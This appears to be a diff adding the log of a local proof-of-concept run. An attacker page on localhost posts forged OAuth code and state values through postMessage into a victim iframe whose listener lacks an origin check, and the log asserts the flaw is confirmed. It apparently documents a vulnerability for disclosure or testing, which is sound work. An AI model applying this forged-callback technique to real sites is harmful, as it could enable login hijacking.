@@ -1,0 +1,23 @@
+[2026-05-10T12:26:35.852Z] launching chromium
+[2026-05-10T12:26:36.432Z] opening attacker page: http://localhost:8002/
+[console:error] Failed to load resource: the server responded with a status of 404 (Not Found)
+[2026-05-10T12:26:37.787Z] clicking 'Iframe-victim and post forged {code, state}'
+[console:log] Victim loaded at http://127.0.0.1:8001 (top-level page)
+[console:log] postMessage listener installed (no origin check, as in connectWallet.ts L134-L149)
+[console:log] [attacker] posted forged payload to victim iframe
+[console:log] >>> [VULN] message received from origin=http://localhost:8002
+[console:log]     payload: code=ATTACKER_CODE_bcu4ls..., state=ATTACKER_STATE_04zos...
+[console:log]     URL mutated: http://127.0.0.1:8001/?code=ATTACKER_CODE_bcu4lst7b2i&state=ATTACKER_STATE_04zos22a9nny
+[console:log]     auth.loginCallback() rejected: No matching state found in storage
+[2026-05-10T12:26:41.850Z] victim iframe URL is now: http://127.0.0.1:8001/?
+
+----- VICTIM ON-PAGE LOG -----
+[2026-05-10T12:26:38.272Z] Victim loaded at http://127.0.0.1:8001 (top-level page)
+[2026-05-10T12:26:38.273Z] postMessage listener installed (no origin check, as in connectWallet.ts L134-L149)
+[2026-05-10T12:26:38.280Z] >>> [VULN] message received from origin=http://localhost:8002
+[2026-05-10T12:26:38.280Z]     payload: code=ATTACKER_CODE_bcu4ls..., state=ATTACKER_STATE_04zos...
+[2026-05-10T12:26:38.281Z]     URL mutated: http://127.0.0.1:8001/?code=ATTACKER_CODE_bcu4lst7b2i&state=ATTACKER_STATE_04zos22a9nny
+[2026-05-10T12:26:38.282Z]     auth.loginCallback() rejected: No matching state found in storage
+[2026-05-10T12:26:43.290Z] assert: handler fired (no origin check) ........ YES (vuln)
+[2026-05-10T12:26:43.290Z] assert: victim URL mutated by attacker .......... YES (vuln)
+[2026-05-10T12:26:43.290Z] assert: auth.loginCallback() invoked ............ YES (vuln)
